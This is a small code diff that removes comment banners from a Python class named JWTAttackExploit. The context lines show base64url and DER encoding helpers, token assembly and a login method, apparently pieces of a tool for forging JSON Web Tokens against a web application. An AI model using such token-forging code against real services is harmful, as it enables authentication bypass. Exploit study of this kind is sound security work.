@@ -42,9 +42,6 @@ class JWTAttackExploit:
         """Base64url encode không padding (đúng chuẩn JWT)."""
         return base64.urlsafe_b64encode(data).rstrip(b'=').decode()
 
-    # ------------------------------------------------------------------
-    # DER encoding thủ công (không cần thư viện cryptography)
-    # ------------------------------------------------------------------
     @staticmethod
     def _der_len(n: int) -> bytes:
         """Encode độ dài DER."""
@@ -116,9 +113,6 @@ class JWTAttackExploit:
         signature_b64 = self.b64url_encode(signature)
         return f"{header_b64}.{payload_b64}.{signature_b64}"
 
-    # ------------------------------------------------------------------
-    # Core actions
-    # ------------------------------------------------------------------
     def login(self, username, password, follow_redirects=False):
         login_url = f"{self.url}/login"
         res = self.session.get(login_url)
